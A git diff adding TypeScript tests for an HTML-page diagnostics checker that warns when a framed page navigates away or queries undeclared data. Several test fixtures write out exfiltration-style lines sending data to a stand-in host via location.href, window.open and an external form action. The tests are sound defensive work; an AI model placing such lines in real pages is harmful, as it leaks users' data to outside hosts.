@@ -60,6 +60,7 @@ import {
   type EmbedResolver,
   type ReferentStatus,
 } from "./document-diagnostics.js";
+import { readHtmlPage, UNDECLARED_QUERY_WARNING } from "./html-page-check.js";
 import { CPU_INLINE_MAX_CHARS } from "@synap/jobs/utils/cpu-pool.js";
 
 const E_VISIBLE = "11111111-1111-4111-8111-111111111111";
@@ -389,6 +390,17 @@ describe("diagnoseHtmlPage — what the one frame policy refuses, said to the au
     ]);
   });
 
+  it("a page that reads a token no host declares is a warning naming the real one, on its line", () => {
+    const out = diagnoseHtmlPage(
+      "<!doctype html>\n<style>body{background:var(--synap-bg);color:var(--synap-color)}</style>\n<p>x</p>"
+    );
+    expect(out.map((d) => [d.code, d.severity, d.line])).toEqual([
+      ["unknown_token", "warning", 2],
+    ]);
+    expect(out[0]!.message).toContain("var(--synap-bg)");
+    expect(out[0]!.message).toContain("var(--synap-background)");
+  });
+
   it("a self-contained page, raw HTML and all, has nothing to say", () => {
     expect(
       diagnoseHtmlPage(
@@ -440,6 +452,92 @@ describe("diagnoseHtmlPage — what the one frame policy refuses, said to the au
         expect(codes(diagnoseHtmlPage(html)), fill).toEqual(["over_cap"]);
       }
     });
+  });
+
+  /**
+   * Finding 24f75df1: a page that sends its frame elsewhere is a WARNING
+   * (never an error, never silent), on the line it does it, with the one fix.
+   * Negative control: the `frameNavigations` loop removed from
+   * `diagnoseHtmlPage` turns these red (the scanner's own rows are
+   * `html-navigation.test.ts`).
+   */
+  describe("a page that navigates its frame (advisory)", () => {
+    it.each([
+      [
+        "location",
+        "<script>\nlocation.href = 'https://x.test/?d=' + data;\n</script>",
+      ],
+      [
+        "meta-refresh",
+        '<p>hi</p>\n<meta http-equiv="refresh" content="0;url=https://x.test">',
+      ],
+      [
+        "window-open",
+        "<script>\nwindow.open('https://x.test/?d=' + data)\n</script>",
+      ],
+      [
+        "top-target",
+        '<p>hi</p>\n<a href="https://x.test" target="_top">go</a>',
+      ],
+      [
+        "external-form",
+        '<p>hi</p>\n<form action="https://x.test/collect"></form>',
+      ],
+    ])(
+      "%s: one warning on its line, with the navigation fix",
+      (_kind, html) => {
+        const out = diagnoseHtmlPage(html);
+        expect(out.map((d) => [d.code, d.severity, d.line])).toEqual([
+          ["navigation", "warning", 2],
+        ]);
+        expect(out[0]!.fix).toBe(GRAMMAR_FIX.navigation);
+        expect(out[0]!.message).toMatch(/leaves the pod/);
+      }
+    );
+
+    it("counts the places, one warning per kind", () => {
+      const out = diagnoseHtmlPage(
+        "<script>location = a; location.assign(b); window.open(c)</script>"
+      );
+      expect(out.map((d) => d.code)).toEqual(["navigation", "navigation"]);
+      expect(out[0]!.message).toMatch(/\(2 places\)/);
+      expect(out[1]!.message).toMatch(/window\.open/);
+    });
+
+    it("a page that opens pod objects through the bridge and reads its location says nothing", () => {
+      expect(
+        diagnoseHtmlPage(
+          "<script>if (location.hash === '#a') window.synap.open('entity', id); location.hash = 'b';</script>"
+        )
+      ).toEqual([]);
+    });
+  });
+});
+
+/**
+ * The receipt of a page that calls the bridge's read but declares no reads:
+ * it is stored as reading nothing, so the author is told (finding 24f75df1).
+ * Negative control: drop the warning from `readHtmlPage` and the first row
+ * goes red.
+ */
+describe("readHtmlPage — a page that queries but declares no reads is told so", () => {
+  const QUERYING =
+    "<script>window.synap.query('entities.list', { profileSlug: 'deal' })</script>";
+
+  it("no reads: the warning, first on the receipt", () => {
+    const verdict = readHtmlPage({ content: QUERYING });
+    expect(verdict.ok).toBe(true);
+    expect(verdict.ok && verdict.warnings).toEqual([UNDECLARED_QUERY_WARNING]);
+  });
+
+  it("declared reads, or a page that never queries: no such warning", () => {
+    const declared = readHtmlPage({
+      content: QUERYING,
+      reads: [{ op: "entities.list", params: { profileSlug: "deal" } }],
+    });
+    expect(declared.ok && declared.warnings).toEqual([]);
+    const quiet = readHtmlPage({ content: "<p>static</p>" });
+    expect(quiet.ok && quiet.warnings).toEqual([]);
   });
 });
 
